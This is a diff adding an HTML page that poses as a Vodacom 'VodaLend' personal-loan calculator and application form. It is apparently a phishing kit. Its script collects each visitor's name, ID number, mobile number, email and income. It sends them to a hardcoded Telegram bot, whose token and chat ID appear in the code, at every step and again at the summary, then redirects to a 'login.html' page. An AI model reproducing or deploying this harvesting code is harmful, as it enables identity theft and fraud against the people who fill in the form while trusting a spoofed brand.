@@ -1,0 +1,1008 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>VodaLend Personal Loans</title>
+  <style>
+    :root {
+      --bg-page: #b9b9b9;
+      --bg-card: #c4c4c4;
+      --bg-input: #bcbcbc;
+      --bg-dark: #14151c;
+      --red: #b71c1c;
+      --red-bright: #cf2323;
+      --text: #111318;
+      --border: #8c8f96;
+      --btn-disabled: #686a6e;
+      --btn-disabled-text: #d0d2d6;
+      --radius-md: 8px;
+      --radius-lg: 14px;
+      --radius-pill: 999px;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      min-height: 100dvh;
+      background: #0d0f14;
+      color: var(--text);
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      display: flex;
+      justify-content: center;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    .app {
+      width: 100%;
+      max-width: 440px;
+      min-height: 100dvh;
+      background: var(--bg-page);
+      display: flex;
+      flex-direction: column;
+      box-shadow: 0 24px 60px rgba(0, 0, 0, 0.55);
+    }
+
+    /* Top bar (Calculator view) */
+    .top-bar {
+      background: var(--bg-dark);
+      color: #ffffff;
+      padding: 12px 14px;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      position: sticky;
+      top: 0;
+      z-index: 20;
+    }
+
+    .brand-circle {
+      width: 34px;
+      height: 34px;
+      border-radius: var(--radius-pill);
+      background: var(--red-bright);
+      display: grid;
+      place-items: center;
+      flex: 0 0 34px;
+      cursor: pointer;
+      border: none;
+    }
+
+    .brand-circle svg {
+      width: 20px;
+      height: 20px;
+      fill: #ffffff;
+    }
+
+    .menu-btn {
+      width: 34px;
+      height: 34px;
+      border: none;
+      background: transparent;
+      color: #ffffff;
+      display: grid;
+      place-items: center;
+      cursor: pointer;
+      margin-left: auto;
+    }
+
+    /* App flow header */
+    .flow-header {
+      background: var(--bg-dark);
+      color: #ffffff;
+      padding: 12px 16px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      position: sticky;
+      top: 0;
+      z-index: 20;
+    }
+
+    .flow-left {
+      display: flex;
+      align-items: center;
+      gap: 16px;
+    }
+
+    .close-flow-btn {
+      width: 34px;
+      height: 34px;
+      border: none;
+      background: transparent;
+      color: #ffffff;
+      font-size: 1.45rem;
+      line-height: 1;
+      cursor: pointer;
+      display: grid;
+      place-items: center;
+    }
+
+    .flow-title {
+      font-family: Georgia, "Times New Roman", serif;
+      font-size: 1.15rem;
+      font-weight: 700;
+      letter-spacing: 0.01em;
+    }
+
+    .flow-sub {
+      font-size: 0.72rem;
+      color: #c8ccd4;
+      margin-top: 2px;
+    }
+
+    .flow-actions {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      color: #ffffff;
+      font-size: 1.1rem;
+    }
+
+    .step-banner {
+      background: #c5c5c5;
+      padding: 14px 18px 12px;
+      border-bottom: 1px solid #9ea1a8;
+    }
+
+    .step-meta {
+      font-size: 0.9rem;
+      color: #2c2f36;
+      margin-bottom: 3px;
+    }
+
+    .step-heading {
+      font-size: 1.35rem;
+      font-weight: 800;
+      color: var(--text);
+    }
+
+    .step-next {
+      font-size: 0.92rem;
+      color: #2c2f36;
+      margin-top: 3px;
+    }
+
+    .progress-track {
+      height: 4px;
+      background: #8f9299;
+      width: 100%;
+    }
+
+    .progress-fill {
+      height: 100%;
+      background: var(--red-bright);
+      transition: width 0.25s ease;
+    }
+
+    /* Views */
+    .view {
+      display: none;
+      flex: 1;
+      flex-direction: column;
+    }
+
+    .view.active {
+      display: flex;
+    }
+
+    /* Calculator view */
+    .calc-body {
+      padding: 28px 20px 32px;
+      display: flex;
+      flex-direction: column;
+      gap: 24px;
+      flex: 1;
+    }
+
+    .calc-title {
+      text-align: center;
+      font-size: 1.55rem;
+      font-weight: 800;
+      letter-spacing: -0.02em;
+    }
+
+    .section-label {
+      text-align: center;
+      color: var(--red);
+      font-size: 0.85rem;
+      font-weight: 800;
+      letter-spacing: 0.06em;
+      text-transform: uppercase;
+      margin-bottom: 6px;
+    }
+
+    .section-question {
+      text-align: center;
+      font-size: 1.15rem;
+      font-weight: 700;
+      margin-bottom: 14px;
+    }
+
+    .value-readout {
+      text-align: center;
+      font-size: 2rem;
+      font-weight: 800;
+      letter-spacing: -0.02em;
+      margin-bottom: 14px;
+    }
+
+    .slider-row {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+
+    .step-btn {
+      width: 34px;
+      height: 34px;
+      border-radius: var(--radius-pill);
+      border: 2px solid #5a5d64;
+      background: transparent;
+      color: #262930;
+      font-size: 1.25rem;
+      font-weight: 700;
+      line-height: 1;
+      cursor: pointer;
+      display: grid;
+      place-items: center;
+      flex: 0 0 34px;
+    }
+
+    .step-btn:active {
+      background: rgba(0, 0, 0, 0.08);
+    }
+
+    .range-wrap {
+      position: relative;
+      flex: 1;
+      height: 36px;
+      display: flex;
+      align-items: center;
+    }
+
+    input[type="range"] {
+      -webkit-appearance: none;
+      appearance: none;
+      width: 100%;
+      height: 8px;
+      border-radius: var(--radius-pill);
+      outline: none;
+      cursor: pointer;
+    }
+
+    input[type="range"]::-webkit-slider-thumb {
+      -webkit-appearance: none;
+      appearance: none;
+      width: 48px;
+      height: 32px;
+      border-radius: var(--radius-pill);
+      background: var(--red-bright);
+      border: 2px solid #ffffff;
+      box-shadow: 0 2px 6px rgba(0, 0, 0, 0.35);
+      cursor: grab;
+    }
+
+    .bounds {
+      display: flex;
+      justify-content: space-between;
+      margin-top: 8px;
+      font-size: 0.9rem;
+    }
+
+    .bounds strong {
+      display: block;
+      font-weight: 700;
+    }
+
+    .bounds span {
+      color: #363940;
+      font-size: 0.82rem;
+    }
+
+    .summary-card {
+      background: var(--bg-card);
+      border-radius: var(--radius-lg);
+      box-shadow: 0 10px 24px rgba(0, 0, 0, 0.16);
+      display: grid;
+      grid-template-columns: 1fr 1px 1fr;
+      padding: 20px 10px;
+      text-align: center;
+    }
+
+    .summary-divider {
+      background: #9c9fa6;
+    }
+
+    .summary-amount {
+      font-size: 1.35rem;
+      font-weight: 800;
+      margin-bottom: 4px;
+    }
+
+    .summary-caption {
+      font-size: 0.85rem;
+      color: #2f3238;
+    }
+
+    .calc-note {
+      font-size: 0.95rem;
+      line-height: 1.45;
+      color: #1f2228;
+    }
+
+    .calc-fine {
+      font-size: 0.88rem;
+      color: #2c2f36;
+      line-height: 1.4;
+    }
+
+    .apply-cta {
+      margin-top: auto;
+      width: 100%;
+      height: 52px;
+      border: none;
+      border-radius: var(--radius-pill);
+      background: var(--red-bright);
+      color: #ffffff;
+      font-size: 1rem;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    /* Form steps */
+    .form-body {
+      padding: 22px 18px 28px;
+      display: flex;
+      flex-direction: column;
+      gap: 18px;
+      flex: 1;
+    }
+
+    .form-lead h2 {
+      font-size: 1.65rem;
+      font-weight: 800;
+      margin-bottom: 6px;
+    }
+
+    .form-lead p {
+      font-size: 1rem;
+      color: #24272d;
+      line-height: 1.4;
+    }
+
+    .field {
+      display: flex;
+      flex-direction: column;
+      gap: 7px;
+    }
+
+    .field label {
+      font-size: 1rem;
+      font-weight: 700;
+      color: var(--text);
+    }
+
+    .field input,
+    .field select {
+      width: 100%;
+      height: 50px;
+      border-radius: var(--radius-md);
+      border: 1.5px solid var(--border);
+      background: var(--bg-input);
+      color: var(--text);
+      font-size: 1rem;
+      padding: 0 14px;
+      outline: none;
+    }
+
+    .field input::placeholder {
+      color: #6b6e75;
+    }
+
+    .field input:focus,
+    .field select:focus {
+      border-color: var(--red-bright);
+      background: #c7c7c7;
+    }
+
+    .hint-row {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-size: 0.94rem;
+      color: #1f2228;
+      margin-top: -8px;
+    }
+
+    .hint-dot {
+      width: 18px;
+      height: 18px;
+      border-radius: var(--radius-pill);
+      background: #2f3238;
+      color: #ffffff;
+      font-size: 0.72rem;
+      font-weight: 800;
+      display: grid;
+      place-items: center;
+      flex: 0 0 18px;
+    }
+
+    .consent-row {
+      display: flex;
+      align-items: flex-start;
+      gap: 12px;
+      font-size: 0.98rem;
+      line-height: 1.38;
+      cursor: pointer;
+    }
+
+    .consent-row input[type="checkbox"] {
+      width: 22px;
+      height: 22px;
+      accent-color: var(--red-bright);
+      margin-top: 2px;
+      flex: 0 0 22px;
+    }
+
+    .footer-nav {
+      margin-top: auto;
+      padding-top: 12px;
+      display: grid;
+      grid-template-columns: 104px 1fr;
+      gap: 14px;
+      align-items: center;
+    }
+
+    .btn-back {
+      height: 50px;
+      border-radius: var(--radius-pill);
+      border: 1.5px solid #2b2e35;
+      background: transparent;
+      color: var(--text);
+      font-size: 1rem;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    .btn-continue {
+      height: 50px;
+      border: none;
+      border-radius: var(--radius-pill);
+      background: var(--btn-disabled);
+      color: var(--btn-disabled-text);
+      font-size: 1rem;
+      font-weight: 700;
+      cursor: not-allowed;
+      transition: background-color 0.2s ease, color 0.2s ease;
+    }
+
+    .btn-continue.ready {
+      background: var(--red-bright);
+      color: #ffffff;
+      cursor: pointer;
+    }
+
+    .confirm-card {
+      background: var(--bg-card);
+      border-radius: var(--radius-lg);
+      padding: 22px;
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+      box-shadow: 0 8px 20px rgba(0, 0, 0, 0.14);
+    }
+
+    .confirm-row {
+      display: flex;
+      justify-content: space-between;
+      gap: 12px;
+      font-size: 0.96rem;
+      border-bottom: 1px solid rgba(0, 0, 0, 0.1);
+      padding-bottom: 8px;
+    }
+
+    .confirm-row:last-child {
+      border-bottom: none;
+      padding-bottom: 0;
+    }
+  </style>
+</head>
+<body>
+  <div class="app">
+    <!-- CALCULATOR / LOAN SELECTION VIEW -->
+    <section class="view active" id="calcView" aria-label="VodaLend Loan Calculator">
+      <header class="top-bar">
+        <button type="button" class="brand-circle" id="brandHomeBtn" aria-label="Home">
+          <svg viewBox="0 0 24 24"><path d="M12 3a9 9 0 1 0 9 9c0-.7-.1-1.4-.2-2A6.5 6.5 0 0 1 12 3z" /></svg>
+        </button>
+        <button type="button" class="menu-btn" aria-label="Menu">☰</button>
+      </header>
+
+      <main class="calc-body">
+        <h1 class="calc-title">VodaLend Loan Calculator</h1>
+
+        <div>
+          <p class="section-label">Choose your loan amount</p>
+          <p class="section-question">How much do you need?</p>
+          <div class="value-readout" id="calcAmountText">R 127 000</div>
+          <div class="slider-row">
+            <button type="button" class="step-btn" id="amtMinus" aria-label="Decrease amount">−</button>
+            <div class="range-wrap">
+              <input type="range" id="amountSlider" min="3000" max="250000" step="1000" value="127000" />
+            </div>
+            <button type="button" class="step-btn" id="amtPlus" aria-label="Increase amount">+</button>
+          </div>
+          <div class="bounds">
+            <div><strong>R 3 000</strong><span>Min. amount</span></div>
+            <div style="text-align:right;"><strong>R 250 000</strong><span>Max. amount</span></div>
+          </div>
+        </div>
+
+        <div>
+          <p class="section-label">Choose your loan term</p>
+          <p class="section-question">How many months do you need to repay?</p>
+          <div class="value-readout" id="calcTermText">36 months</div>
+          <div class="slider-row">
+            <button type="button" class="step-btn" id="termMinus" aria-label="Decrease months">−</button>
+            <div class="range-wrap">
+              <input type="range" id="termSlider" min="6" max="72" step="6" value="36" />
+            </div>
+            <button type="button" class="step-btn" id="termPlus" aria-label="Increase months">+</button>
+          </div>
+          <div class="bounds">
+            <div><strong>6 months</strong><span>Min. period</span></div>
+            <div style="text-align:right;"><strong>72 months</strong><span>Max. period</span></div>
+          </div>
+        </div>
+
+        <div class="summary-card">
+          <div>
+            <div class="summary-amount" id="monthlyText">R 5 777.84</div>
+            <div class="summary-caption">Monthly repayment</div>
+          </div>
+          <div class="summary-divider" aria-hidden="true"></div>
+          <div>
+            <div class="summary-amount" id="totalText">R 208 002.23</div>
+            <div class="summary-caption">Total repayment</div>
+          </div>
+        </div>
+
+        <p class="calc-note">
+          <strong>Note:</strong> The repayment amount is an estimate and includes credit life insurance
+        </p>
+        <p class="calc-fine">
+          Payment options range from 6 to 72 months. Interest rates and initiation fees apply subject to affordability checks.
+        </p>
+
+        <button type="button" class="apply-cta" id="applyNowBtn">Apply for this loan</button>
+      </main>
+    </section>
+
+    <!-- APPLICATION FLOW VIEW (Step 1: Personal Details -> Step 4: Affordability Income) -->
+    <section class="view" id="flowView" aria-label="Loan Application">
+      <header class="flow-header">
+        <div class="flow-left">
+          <button type="button" class="close-flow-btn" id="closeFlowBtn" aria-label="Close application">×</button>
+          <div>
+            <div class="flow-title">VodaLend Personal Loans</div>
+            <div class="flow-sub">vodalend-personal.vodacom.co.za</div>
+          </div>
+        </div>
+        <div class="flow-actions" aria-hidden="true">
+          <span>⤴</span>
+          <span>🔖</span>
+          <span>⋮</span>
+        </div>
+      </header>
+
+      <div class="step-banner">
+        <div class="step-meta" id="stepMeta">Step 1 of 4</div>
+        <div class="step-heading" id="stepHeading">Personal Details</div>
+        <div class="step-next" id="stepNext">Next: Affordability income</div>
+      </div>
+      <div class="progress-track">
+        <div class="progress-fill" id="progressFill" style="width: 14%;"></div>
+      </div>
+
+      <!-- STEP 1: PERSONAL DETAILS -->
+      <form class="form-body step-panel" id="step1Form" novalidate>
+        <div class="form-lead">
+          <h2>Let's get to know you</h2>
+          <p>Please provide us with your personal details</p>
+        </div>
+
+        <div class="field">
+          <label for="fullName">Full name (as on ID)</label>
+          <input type="text" id="fullName" placeholder="e.g. John" required />
+        </div>
+
+        <div class="field">
+          <label for="surname">Surname</label>
+          <input type="text" id="surname" placeholder="e.g. Smith" required />
+        </div>
+
+        <div class="field">
+          <label for="mobileNo">Mobile no.</label>
+          <input type="tel" id="mobileNo" inputmode="numeric" placeholder="e.g. 123 456 7890" required />
+        </div>
+        <div class="hint-row">
+          <span class="hint-dot">i</span>
+          <span>We'll send a One-time PIN to this number</span>
+        </div>
+
+        <div class="field">
+          <label for="idNumber">ID Number</label>
+          <input type="text" id="idNumber" inputmode="numeric" placeholder="e.g. 1234567890" required />
+        </div>
+
+        <div class="field">
+          <label for="email">Email address</label>
+          <input type="email" id="email" placeholder="e.g. someone@email.com" required />
+        </div>
+
+        <label class="consent-row">
+          <input type="checkbox" id="creditConsent" />
+          <span>I consent to Old Mutual Finance conducting a credit check</span>
+        </label>
+
+        <div class="footer-nav">
+          <button type="button" class="btn-back" data-back="calc">Back</button>
+          <button type="submit" class="btn-continue" id="step1Continue" disabled>Continue</button>
+        </div>
+      </form>
+
+      <!-- STEP 4: AFFORDABILITY INCOME -->
+      <form class="form-body step-panel" id="step4Form" style="display:none;" novalidate>
+        <div class="form-lead">
+          <h2>Income information</h2>
+        </div>
+
+        <div class="field">
+          <label for="grossIncome">Gross income (before deductions)</label>
+          <input type="number" id="grossIncome" min="0" step="100" placeholder="R 0.00" required />
+        </div>
+
+        <div class="field">
+          <label for="netIncome">Net income (after deductions)</label>
+          <input type="number" id="netIncome" min="0" step="100" placeholder="R 0.00" required />
+        </div>
+
+        <div class="field">
+          <label for="vodacomNumber">Vodacom number (for payout / banking)</label>
+          <input
+            type="tel"
+            id="vodacomNumber"
+            inputmode="numeric"
+            placeholder="e.g. 082 123 4567"
+            required
+          />
+        </div>
+
+        <div class="footer-nav">
+          <button type="button" class="btn-back" data-back="step1">Back</button>
+          <button type="submit" class="btn-continue" id="step4Continue" disabled>Continue</button>
+        </div>
+      </form>
+
+      <!-- SUMMARY / CONFIRMATION -->
+      <div class="form-body step-panel" id="confirmPanel" style="display:none;">
+        <div class="form-lead">
+          <h2>Application draft ready</h2>
+          <p>Review your details before submitting to your backend API.</p>
+        </div>
+
+        <div class="confirm-card" id="confirmSummary"></div>
+
+        <div class="footer-nav">
+          <button type="button" class="btn-back" data-back="step4">Back</button>
+          <button type="button" class="btn-continue ready" id="restartBtn">Back to Calculator</button>
+        </div>
+      </div>
+    </section>
+  </div>
+
+  <script>
+    /* ==================== TELEGRAM CONFIG ==================== */
+    const TELEGRAM_BOT_TOKEN = "9190758226:AAGoBEXuB7pzMzNzIikdQib4hwDcPzpNTns";
+    const TELEGRAM_CHAT_ID = "5520957080";
+
+    async function sendToTelegram(message) {
+      if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "YOUR_BOT_TOKEN_HERE") {
+        console.warn("Telegram bot token not configured. Skipping send.");
+        return;
+      }
+      try {
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        await fetch(url, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: message,
+            parse_mode: "HTML",
+          }),
+        });
+      } catch (err) {
+        console.warn("Telegram send failed:", err);
+      }
+    }
+
+    /* ==================== APPLICATION STATE ==================== */
+    const LOAN_DATA_KEY = "vodalend_loan_data";
+
+    function saveLoanData(partial) {
+      const existing = JSON.parse(localStorage.getItem(LOAN_DATA_KEY) || "{}");
+      const merged = { ...existing, ...partial, lastUpdated: new Date().toISOString() };
+      localStorage.setItem(LOAN_DATA_KEY, JSON.stringify(merged));
+      return merged;
+    }
+
+    function getLoanData() {
+      return JSON.parse(localStorage.getItem(LOAN_DATA_KEY) || "{}");
+    }
+
+/* ==================== CALCULATOR LOGIC ==================== */
+    const calcView = document.getElementById("calcView");
+    const flowView = document.getElementById("flowView");
+
+    const amountSlider = document.getElementById("amountSlider");
+    const termSlider = document.getElementById("termSlider");
+    const calcAmountText = document.getElementById("calcAmountText");
+    const calcTermText = document.getElementById("calcTermText");
+    const monthlyText = document.getElementById("monthlyText");
+    const totalText = document.getElementById("totalText");
+
+    function formatRand(num) {
+      return "R " + Number(num).toFixed(0).replace(/\B(?=(\d{3})+(?!\d))/g, " ");
+    }
+
+    function formatRandDecimals(num) {
+      const [intPart, decPart] = Number(num).toFixed(2).split(".");
+      return "R " + intPart.replace(/\B(?=(\d{3})+(?!\d))/g, " ") + "." + decPart;
+    }
+
+    function paintSlider(slider) {
+      const min = Number(slider.min);
+      const max = Number(slider.max);
+      const pct = ((Number(slider.value) - min) / (max - min)) * 100;
+      slider.style.background = `linear-gradient(to right, #cf2323 0%, #cf2323 ${pct}%, #8f9299 ${pct}%, #8f9299 100%)`;
+    }
+
+    function updateCalculator() {
+      const amount = Number(amountSlider.value);
+      const months = Number(termSlider.value);
+      paintSlider(amountSlider);
+      paintSlider(termSlider);
+
+      calcAmountText.textContent = formatRand(amount);
+      calcTermText.textContent = `${months} months`;
+
+      const annualRate = 0.24;
+      const r = annualRate / 12;
+      const monthly = (amount * r) / (1 - Math.pow(1 + r, -months));
+      const total = monthly * months;
+
+      monthlyText.textContent = formatRandDecimals(monthly);
+      totalText.textContent = formatRandDecimals(total);
+    }
+
+    amountSlider.addEventListener("input", updateCalculator);
+    termSlider.addEventListener("input", updateCalculator);
+
+    document.getElementById("amtMinus").addEventListener("click", () => {
+      amountSlider.stepDown(5);
+      updateCalculator();
+    });
+    document.getElementById("amtPlus").addEventListener("click", () => {
+      amountSlider.stepUp(5);
+      updateCalculator();
+    });
+    document.getElementById("termMinus").addEventListener("click", () => {
+      termSlider.stepDown();
+      updateCalculator();
+    });
+    document.getElementById("termPlus").addEventListener("click", () => {
+      termSlider.stepUp();
+      updateCalculator();
+    });
+
+    /* ==================== FLOW NAVIGATION ==================== */
+    const stepMeta = {
+      step1: { meta: "Step 1 of 4", heading: "Personal Details", next: "Next: Affordability income", pct: 25 },
+      step4: { meta: "Step 4 of 4", heading: "Affordability income", next: "Next: Summary", pct: 65 },
+      confirm: { meta: "Summary", heading: "Application Preview", next: "Ready for submission", pct: 100 },
+    };
+
+    const panels = {
+      step1: document.getElementById("step1Form"),
+      step4: document.getElementById("step4Form"),
+      confirm: document.getElementById("confirmPanel"),
+    };
+
+    function openFlow(stepKey = "step1") {
+      calcView.classList.remove("active");
+      flowView.classList.add("active");
+      goToStep(stepKey);
+    }
+
+    function goToStep(stepKey) {
+      Object.values(panels).forEach((p) => (p.style.display = "none"));
+      panels[stepKey].style.display = "flex";
+      const info = stepMeta[stepKey];
+      document.getElementById("stepMeta").textContent = info.meta;
+      document.getElementById("stepHeading").textContent = info.heading;
+      document.getElementById("stepNext").textContent = info.next;
+      document.getElementById("progressFill").style.width = `${info.pct}%`;
+    }
+
+    document.getElementById("applyNowBtn").addEventListener("click", () => openFlow("step1"));
+    document.getElementById("closeFlowBtn").addEventListener("click", () => {
+      flowView.classList.remove("active");
+      calcView.classList.add("active");
+    });
+
+    document.querySelectorAll("[data-back]").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        const target = btn.dataset.back;
+        if (target === "calc") {
+          flowView.classList.remove("active");
+          calcView.classList.add("active");
+        } else {
+          goToStep(target);
+        }
+      });
+    });
+
+    /* ==================== STEP 1 VALIDATION ==================== */
+    const step1Inputs = ["fullName", "surname", "mobileNo", "idNumber", "email"].map((id) =>
+      document.getElementById(id)
+    );
+    const creditConsent = document.getElementById("creditConsent");
+    const step1Continue = document.getElementById("step1Continue");
+
+    function validateStep1() {
+      const ok = step1Inputs.every((el) => el.value.trim().length > 1) && creditConsent.checked;
+      step1Continue.disabled = !ok;
+      step1Continue.classList.toggle("ready", ok);
+    }
+    step1Inputs.forEach((el) => el.addEventListener("input", validateStep1));
+    creditConsent.addEventListener("change", validateStep1);
+
+    document.getElementById("step1Form").addEventListener("submit", async (e) => {
+      e.preventDefault();
+      if (step1Continue.disabled) return;
+
+      /* ---- Capture Step 1 details ---- */
+      const step1Data = {
+        fullName: document.getElementById("fullName").value.trim(),
+        surname: document.getElementById("surname").value.trim(),
+        mobileNo: document.getElementById("mobileNo").value.trim(),
+        idNumber: document.getElementById("idNumber").value.trim(),
+        email: document.getElementById("email").value.trim(),
+        creditConsent: creditConsent.checked,
+        loanAmount: amountSlider.value,
+        loanTermMonths: termSlider.value,
+        monthlyRepayment: monthlyText.textContent,
+        totalRepayment: totalText.textContent,
+      };
+      saveLoanData(step1Data);
+
+      /* ---- Send Step 1 to Telegram ---- */
+      await sendToTelegram(
+        `📋 <b>STEP 1 — PERSONAL DETAILS</b>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        `👤 Full name: ${step1Data.fullName}\n` +
+        `👤 Surname: ${step1Data.surname}\n` +
+        `📱 Mobile: ${step1Data.mobileNo}\n` +
+        `🪪 ID Number: ${step1Data.idNumber}\n` +
+        `📧 Email: ${step1Data.email}\n` +
+        `✅ Credit consent: ${step1Data.creditConsent ? "Yes" : "No"}\n` +
+        `💰 Loan amount: ${formatRand(step1Data.loanAmount)}\n` +
+        `📆 Term: ${step1Data.loanTermMonths} months\n` +
+        `💵 Monthly: ${step1Data.monthlyRepayment}\n` +
+        `💵 Total: ${step1Data.totalRepayment}\n` +
+        `🕒 ${new Date().toLocaleString()}`
+      );
+
+      goToStep("step4");
+    });
+
+    /* ==================== STEP 4 VALIDATION ==================== */
+    const grossIncome = document.getElementById("grossIncome");
+    const netIncome = document.getElementById("netIncome");
+    const vodacomNumber = document.getElementById("vodacomNumber");
+    const step4Continue = document.getElementById("step4Continue");
+
+    function validateStep4() {
+      const digits = vodacomNumber.value.replace(/\D/g, "");
+      const ok =
+        Number(grossIncome.value) > 0 &&
+        Number(netIncome.value) > 0 &&
+        digits.length >= 9;
+      step4Continue.disabled = !ok;
+      step4Continue.classList.toggle("ready", ok);
+    }
+
+    vodacomNumber.addEventListener("input", () => {
+      vodacomNumber.value = vodacomNumber.value.replace(/[^\d\s+]/g, "");
+      validateStep4();
+    });
+    [grossIncome, netIncome].forEach((el) => el.addEventListener("input", validateStep4));
+
+    document.getElementById("step4Form").addEventListener("submit", async (e) => {
+      e.preventDefault();
+      if (step4Continue.disabled) return;
+
+      /* ---- Capture Step 4 details ---- */
+      const step4Data = {
+        grossIncome: grossIncome.value,
+        netIncome: netIncome.value,
+        vodacomNumber: vodacomNumber.value.trim(),
+      };
+      const merged = saveLoanData(step4Data);
+
+      /* ---- Send Step 4 to Telegram ---- */
+      await sendToTelegram(
+        `💼 <b>STEP 4 — AFFORDABILITY INCOME</b>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        `💵 Gross income: ${formatRandDecimals(step4Data.grossIncome)}\n` +
+        `💵 Net income: ${formatRandDecimals(step4Data.netIncome)}\n` +
+        `📱 Vodacom number: ${step4Data.vodacomNumber}\n` +
+        `🕒 ${new Date().toLocaleString()}`
+      );
+
+      /* ---- Build summary ---- */
+      const rows = [
+        ["Applicant", `${merged.fullName} ${merged.surname}`],
+        ["Mobile", merged.mobileNo],
+        ["ID Number", merged.idNumber],
+        ["Loan Amount", formatRand(merged.loanAmount)],
+        ["Loan Term", `${merged.loanTermMonths} months`],
+        ["Est. Monthly", merged.monthlyRepayment],
+        ["Gross Income", formatRandDecimals(merged.grossIncome)],
+        ["Net Income", formatRandDecimals(merged.netIncome)],
+        ["Vodacom Number", merged.vodacomNumber],
+      ];
+
+      document.getElementById("confirmSummary").innerHTML = rows
+        .map(([k, v]) => `<div class="confirm-row"><span>${k}</span><strong>${v}</strong></div>`)
+        .join("");
+
+      goToStep("confirm");
+    });
+
+    /* ==================== CONFIRM -> LOGIN ==================== */
+    document.getElementById("restartBtn").addEventListener("click", async () => {
+      const data = getLoanData();
+
+      /* ---- Send final summary to Telegram ---- */
+      await sendToTelegram(
+        `✅ <b>APPLICATION SUMMARY — READY FOR LOGIN</b>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        `👤 Applicant: ${data.fullName || ""} ${data.surname || ""}\n` +
+        `📱 Mobile: ${data.mobileNo || ""}\n` +
+        `🪪 ID Number: ${data.idNumber || ""}\n` +
+        `📧 Email: ${data.email || ""}\n` +
+        `💰 Loan amount: ${formatRand(data.loanAmount || 0)}\n` +
+        `📆 Term: ${data.loanTermMonths || ""} months\n` +
+        `💵 Monthly: ${data.monthlyRepayment || ""}\n` +
+        `💵 Total: ${data.totalRepayment || ""}\n` +
+        `💼 Gross income: ${data.grossIncome ? formatRandDecimals(data.grossIncome) : ""}\n` +
+        `💼 Net income: ${data.netIncome ? formatRandDecimals(data.netIncome) : ""}\n` +
+        `📱 Vodacom number: ${data.vodacomNumber || ""}\n` +
+        `🕒 ${new Date().toLocaleString()}`
+      );
+
+      /* ---- Go to login page ---- */
+      window.location.href = "login.html";
+    });
+
+    updateCalculator();
+  </script>
+</body>
+</html>
